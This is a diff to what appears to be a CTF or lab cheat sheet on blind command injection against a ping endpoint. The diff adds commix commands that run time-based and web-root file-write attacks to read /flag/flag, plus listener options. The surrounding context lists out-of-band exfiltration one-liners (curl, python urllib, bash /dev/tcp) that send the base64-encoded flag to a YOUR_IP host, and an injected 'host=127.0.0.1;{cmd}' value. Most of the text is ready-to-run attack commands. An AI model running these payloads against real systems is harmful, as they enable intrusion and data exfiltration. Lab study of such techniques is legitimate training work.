@@ -24,6 +24,13 @@ Find the web root from errors, `pwd`, or common paths (`/app/static`, `/var/www/
 ```
 `python scripts/injection/blind_cmd_time.py "$T/ping" --data 'host=127.0.0.1;{cmd}' --file /flag/flag`
 
+Standard tool, commix (`t` = time-based, `f` = writes output into the web root and fetches it):
+```bash
+commix -u "$T/ping" --data "host=127.0.0.1" -p host --batch --technique=t --os-cmd "cat /flag/flag"
+commix -u "$T/ping" --data "host=127.0.0.1" -p host --batch --technique=f --web-root /app/static/
+```
+→ [tools/commix.md](../tools/commix.md)
+
 ## 4. Out-of-band (callback to you)
 ```bash
 ;curl http://YOUR_IP/$(base64 -w0 /flag/flag)
@@ -32,7 +39,7 @@ Find the web root from errors, `pwd`, or common paths (`/app/static`, `/var/www/
 ;python3 -c "import urllib.request,base64;urllib.request.urlopen('http://YOUR_IP/?d='+base64.b64encode(open('/flag/flag','rb').read()).decode())"
 ;bash -c 'cat /flag/flag > /dev/tcp/YOUR_IP/443'              # raw TCP → nc -lvnp 443
 ```
-Listener: `python scripts/xss/catch_server.py --port 443` or `nc -lvnp 443`
+Listener: `nc -lvnp 443`, `python3 -m http.server 80` (the request line shows the data), or `python scripts/xss/catch_server.py --port 443`
 → [tools/oob-listeners.md](../tools/oob-listeners.md). Lab egress allows only 80/443.
 
 ## 5. Reverse shell
